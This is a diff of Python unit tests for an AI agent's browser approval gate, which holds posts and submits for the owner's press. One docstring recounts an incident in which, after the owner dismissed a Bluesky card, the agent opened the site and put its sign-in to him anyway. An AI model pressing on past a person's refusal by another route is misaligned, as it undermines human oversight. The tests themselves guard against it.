     held = lambda: [json.loads(r['DraftText']) for r in s._rows("SELECT * FROM review WHERE TaskId=? AND Kind='action' AND Status='pending'", (tid,))
                     if json.loads(r['DraftText']).get('action') == 'browser_act']
     def click(fields):
-        pg = {'url': 'https://x.example/home', 'open': True, 'elements': snap, 'fields': fields, 'name': 'X'}
+        from taskuary import connectorcatalog as cat
+        pg = {'url': 'https://' + cat.by_type('x')['hosts'][0] + '/home', 'open': True, 'elements': snap, 'fields': fields, 'name': 'X'}
         with mock.patch.object(bg, 'page', return_value=pg), verdict(speaks), mock.patch.object(bg, 'watch', None), mock.patch.object(bg, '_run', lambda sid, a, w, t: (0, '')), \
              mock.patch('taskuary.signin.acting', lambda *a, **k: None):
-            return bg.check(s, tid, 'run1', "agent-browser click '@e11'", Brain(None))['hookSpecificOutput']['permissionDecisionReason']
+            return gate.reason(bg.check(s, tid, 'run1', "agent-browser click '@e11'", Brain(None)))
     said = click([pic])
     assert held() == [], 'no Approve stands over an empty box'
     assert "the page's box is empty" in said and 'the file close.png' in said and 'Type the post' in said, said
     assert click([pic]) == said and held() == [], 'pressed again over the same empty box: the same answer, and still no card'
-    click([words, pic])
-    [p] = held()
-    assert p['card'] == card and bg.held_says(p) == 'Publish your post on X - the page holds "Northwind now closes its books in four days." · the file close.png'
+    assert click([words, pic]) == '' and held() == [], 'the post typed in beside its picture: his press covers its Post'
+
+
+def test_a_click_that_names_no_control_is_never_put_to_him_the_agent_is_told_the_fix():
+    """Walk 26, 2026-11-27 (HIPAA AI): the post typed and its picture on the page, the agent ran `agent-browser click @e6` bare in PowerShell,
+    which takes @e6 as its own - so `click` reached the gate naming nothing. It was held as the post's last press; he approved it twice, and
+    each ran a click on nothing: "the page did not take it". A press with nothing to press is no card: the agent is answered with the fix."""
+    s = MemoryStore(); tid = Factory(s).task('Post the four-day close')
+    post = {'action': 'run_tool', 'type': 'x_post', 'network': 'X', 'text': 'Northwind now closes its books in four days.'}
+    card = s.add_review({'TaskId': tid, 'Kind': 'action', 'Status': 'pending', 'DraftText': json.dumps(post), 'Reason': 'the agent proposes to post on X'})
+    s.decide_review(card, 'approved', json.dumps({**post, 'result': {'browser': True}}), 'owner')            # ...he pressed Post via the browser
+    pg = {'url': 'https://x.example/home', 'open': True, 'elements': '- textbox "What is happening?!" [ref=e4]\n- button "Post" [ref=e6]', 'name': 'X',
+          'fields': [{'k': 'text', 't': 'textarea', 'f': 0, 'v': 'Northwind now closes its books in four days.'}]}
+    speaks = {'big': True, 'kind': 'speaks', 'sure': True, 'irreversible': True, 'what': 'Post to X'}
+    def click(cmd):
+        with mock.patch.object(bg, 'page', return_value=pg), verdict(speaks), mock.patch.object(bg, 'watch', None), mock.patch.object(bg, '_run', lambda sid, a, w, t: (0, '')), \
+             mock.patch('taskuary.signin.acting', lambda *a, **k: None):
+            return bg.check(s, tid, 'run1', cmd, Brain(None))['hookSpecificOutput']['permissionDecisionReason']
+    held = lambda: [p for r in s._rows("SELECT * FROM review WHERE TaskId=? AND Kind='action' AND Status='pending'", (tid,))
+                    if (p := json.loads(r['DraftText'])).get('action') == 'browser_act']
+    said = click('agent-browser click')
+    assert held() == [], 'a click on nothing is never his to approve'
+    assert 'click names nothing to click' in said and 'Give its ref' in said, said
+    click('agent-browser click "@e6"')
+    assert [p['args'] for p in held()] == [['click', '@e6']], 'named, the same press is held as ever'
+
+
+def test_the_agents_own_held_post_click_that_sent_its_composer_reads_as_the_post_it_was():
+    """Walk 5: the agent's own Post click, held by the browser gate and approved, read "Ran on the page" - no link, no picture. Where the
+    composer's words left it and a new post carries them, its card is that post: Posted on the site, with its picture, its link. A click that
+    sent nothing (the words still in the box) stays a click. Its composer is the invented one (testing.Composer), answering sitepost's scripts."""
+    from taskuary import card, signin, testing
+    words = 'The ledger export now rounds totals to cents.'
+    class Page(testing.Composer):
+        def js(self, e):
+            if e == sitepost.WORDS: return '' if self.clicked else self.typed.get('words', '')
+            return super().js(e)
+    c = Page(form=False, went='https://social.example/p/2'); c.typed['words'] = words
+    act = {'action': 'browser_act', 'name': 'Hearth', 'site': 'social.example', 'what': 'click the "Share" button', 'fields': [{'t': 'file', 'v': 'C:/files/ledger.png'}]}
+    with mock.patch.object(signin, 'looking', lambda sid, f, default=None: f(c)), mock.patch.object(bg, 'STILL_HELD', 0):
+        assert bg.composed('run1') == words
+        assert bg.own_post('run1', words, act) == {}, 'nothing sent: the words still in the box - a click, never a post'
+        c.clicked = 1
+        got = bg.own_post('run1', words, act)
+    assert got == {'browser': True, 'done': 'posted', 'url': 'https://social.example/p/2', 'picture': True, 'image': 'ledger.png'}, got
+    s = MemoryStore(); tid = s.create_task({'Title': 'Post the ledger change', 'Kind': 'general', 'Status': 'open'}, 'owner')
+    rid = s.add_review({'TaskId': tid, 'Kind': 'action', 'Status': 'pending', 'DraftText': json.dumps(act)})
+    s.decide_review(rid, 'approved', json.dumps({**act, 'result': {'performed': act['what'], **got}}), 'owner')
+    v = card.view(s, s.get_review(rid))
+    assert (v['post'], v['url'], v['words']) == ('posted', 'https://social.example/p/2', 'Posted on Hearth with its picture - https://social.example/p/2.'), v
+
+
+class NothingAfterHisNo(unittest.TestCase):
+    def test_a_post_card_he_dismissed_never_leads_to_its_sites_sign_in(self):
+        """Walk 42: he dismissed the Bluesky card, and the agent opened bsky.app and handed him its sign-in for that same post. His no stands
+        (locked rule 5: nothing put to him beside or after it) - connected or not; a card it raises anew is the way on, and its page then is."""
+        s = MemoryStore()
+        tid = s.create_task({'Title': 'Posts about the ledger portal', 'Kind': 'general', 'Status': 'in_progress'}, 'owner')
+        post = lambda: s.add_review({'TaskId': tid, 'Kind': 'action', 'Status': 'pending', 'Reason': 'post on Bluesky',
+                                     'DraftText': json.dumps({'action': 'run_tool', 'type': 'bluesky_post', 'text': 'The ledger portal is live.'})})
+        rid = post()
+        s.decide_review(rid, 'rejected', None, 'owner')
+        self.assertIn('dismissed the Bluesky card', bg.card_first(s, tid, 'https://bsky.app/login'))
+        post()                                                   # ...a new card of its own: his no was about the one before
+        self.assertNotIn('dismissed', bg.card_first(s, tid, 'https://bsky.app/login'))
+
+
+def test_his_press_on_a_held_submit_tells_its_agent_the_page_that_came_back():
+    """Both engines' eval round (a supplier registration, reviewed, a restart, then his Submit): the agent was told the address the press left -
+    the same as before it - and never the portal's own reference on the page that came back, which no address brings back. It hears the page
+    after his press as every act of its browser answers it."""
+    from taskuary import apiagent, events, general, signin
+    s = MemoryStore(); tid = Factory(s).task('Register Northwind Catering as a supplier')
+    p = {'action': 'browser_act', 'sid': 'run1', 'args': ['click', '@e8'], 'command': 'agent-browser click @e8', 'what': 'click the "Submit registration" button',
+         'site': 'portal.vendor.example', 'url': 'https://portal.vendor.example/register'}
+    came = 'PAGE https://portal.vendor.example/register\n- heading "Registration received" [level=2, ref=e14]\n- StaticText "Thank you. Reference PR-7731."'
+    told = []
+    with mock.patch.object(browserview, 'state', return_value={'open': True, 'url': p['url']}), mock.patch.object(bg, 'held_tab', return_value=''), \
+         mock.patch.object(signin, 'form_state', return_value={}), mock.patch.object(signin, 'acting'), \
+         mock.patch.object(bg, 'page', return_value={'url': p['url'], 'elements': ''}), mock.patch.object(apiagent, '_look', lambda sid, a: came), \
+         mock.patch.object(general, 'to_agent', lambda st, t, said='', *a, **k: told.append(said) or 'woke'):
+        out = bg._perform(s, tid, p, run=lambda sid, a: (0, '✓ Done'))
+    heard = '\n'.join([*told, *map(str, events.take(s, tid))])
+    assert out['performed'] and 'Reference PR-7731' in heard, f'the page that came back was not told: {heard[:400]}'
+    assert 'PR-7731' not in json.dumps(out), "the card says what ran, never the whole page"
+
+
+class HisPressOnAHeldSendIsTheSitesSubmit(unittest.TestCase):
+    """His live app, 2026-12-04: a comment to a subreddit, the network not connected. The agent's click was held as "Post your comment on Reddit
+    in r/<sub>", his press ran it - "Ran on the page", nothing went up - and the agent's click on the composer's own "Comment" raised a second
+    card for the same words. Locked rule 1: that one press is his yes for the site's own send of exactly those words. Where the composer held
+    words at his press and they did not go up, the next click on that site that is the composer's own submit - however it is labelled - while
+    the composer holds exactly those words runs unheld, once. Any other control, other words or another site waits for his press. Invented
+    people; the composer's structure (its words box, its submit controls) is read on the page (SUBMIT), stood in here."""
+    WORDS = 'Same here - the wheels wore out after a year, the frame is fine.'
+    BEFORE = '- textbox "Join the conversation" [ref=e5]\n- button "Bold" [ref=e6]\n- button "Comment" [ref=e7]'
+    NOW = ('- textbox "Join the conversation" [ref=e9]\n- button "Bold" [ref=e10]\n- button "Comment" [ref=e11]\n- button "Reply" [ref=e12]\n'
+           '- button "Delete" [ref=e13]')
+
+    def setUp(self):
+        from taskuary import connectorcatalog as cat
+        self.thread = 'https://www.' + cat.by_type('reddit')['hosts'][0] + '/r/strollers/comments/abc/wheels/'
+        self.s = MemoryStore(); self.tid = Factory(self.s).task('Answer the stroller thread')
+        self.composer = {'words': self.WORDS, 'sends': ['comment']}
+
+    def check(self, ref, snap=None, url=None):
+        "One click on the page as the gate reads it - the judge reads every click as speaking for him. -> (the refusal or '', the cards waiting)."
+        pg = {'url': url or self.thread, 'open': True, 'elements': snap or self.NOW, 'name': 'Reddit', 'fields': [], 'typed': ''}
+        speaks = {'big': True, 'kind': 'speaks', 'sure': True, 'irreversible': True, 'what': 'Post your comment on Reddit in r/strollers'}
+        page = SimpleNamespace(js=lambda src: dict(self.composer))
+        bg._PAGES['run1'] = pg
+        with mock.patch.object(bg, 'page', return_value=pg), verdict(speaks), mock.patch.object(bg, 'watch', None), \
+             mock.patch.object(bg, '_run', lambda sid, a, w, t: (0, '')), mock.patch('taskuary.signin.acting', lambda *a, **k: None), \
+             mock.patch('taskuary.signin.looking', lambda sid, f, default=None: f(page)):
+            out = bg.check(self.s, self.tid, 'run1', f"agent-browser click '{ref}'", Brain(None))
+        return (gate.reason(out) if out else ''), [r for r in self.s._rows("SELECT * FROM review WHERE TaskId=? AND Kind='action' AND Status='pending'", (self.tid,))]
+
+    def pressed(self):
+        "Card 1: the agent's click held, then his press runs it on the page - the composer held the words, and nothing went up."
+        no, held = self.check('@e7', self.BEFORE)
+        assert no and len(held) == 1, (no, held)
+        pg = {'url': self.thread, 'open': True, 'elements': self.BEFORE, 'name': 'Reddit', 'fields': []}
+        with mock.patch.object(browserview, 'state', lambda sid, fresh=False: {'open': True, 'url': self.thread}), \
+             mock.patch.object(bg, 'held_tab', return_value=''), mock.patch.object(bg, 'page', return_value=pg), \
+             mock.patch('taskuary.signin.form_state', lambda sid: {}), mock.patch('taskuary.signin.acting', lambda *a, **k: None), \
+             mock.patch.object(bg, 'composed', lambda sid: self.WORDS), mock.patch.object(bg, 'own_post', lambda *a: {}), \
+             mock.patch.object(bg, '_page_after', lambda sid: ''), mock.patch.object(bg, 'outcome', lambda *a, **k: ''), \
+             mock.patch.object(bg, '_tell', lambda *a, **k: None), mock.patch.object(bg, '_run', lambda *a, **k: (0, 'Done')):
+            verdicts.decide(self.s, self.s.get_review(held[0]['ReviewId']), 'approve')
+        r = self.s.get_review(held[0]['ReviewId'])
+        assert r['Status'] == 'approved' and json.loads(r['FinalText'])['result']['composed'] == self.WORDS, r['FinalText']
+
+    def test_the_composers_comment_submit_runs_on_his_one_press_once(self):
+        self.pressed()
+        self.assertEqual(self.check('@e11'), ('', []), 'the composer\'s own "Comment" is the send his press was for - no second card')
+        no, held = self.check('@e11')
+        self.assertTrue(no and len(held) == 1, 'his yes went with that one send: a second send of it waits for his press')
+
+    def test_a_submit_labelled_reply_is_the_same_submit(self):
+        self.composer = {'words': self.WORDS, 'sends': ['reply']}
+        self.pressed()
+        self.assertEqual(self.check('@e12'), ('', []))
+
+    def test_any_other_control_other_words_or_another_site_still_waits(self):
+        self.pressed()
+        no, held = self.check('@e13')
+        self.assertIn("not the composer's own submit", no); self.assertEqual(len(held), 1)
+        self.s._exec("UPDATE review SET Status='closed_unsent' WHERE TaskId=? AND Status='pending'", (self.tid,))
+        self.composer = {'words': self.WORDS + ' Edited.', 'sends': ['comment']}
+        no, held = self.check('@e11')
+        self.assertIn('does not hold exactly the words', no); self.assertEqual(len(held), 1)
+        self.s._exec("UPDATE review SET Status='closed_unsent' WHERE TaskId=? AND Status='pending'", (self.tid,))
+        self.composer = {'words': self.WORDS, 'sends': ['comment']}
+        no, held = self.check('@e11', url='https://forum.vendor.example/t/strollers')
+        self.assertTrue(no and len(held) == 1, 'another site is no yes of his')
+        self.s._exec("UPDATE review SET Status='closed_unsent' WHERE TaskId=? AND Status='pending'", (self.tid,))
+        self.assertEqual(self.check('@e11'), ('', []), 'none of those spent his yes: the real submit still runs')
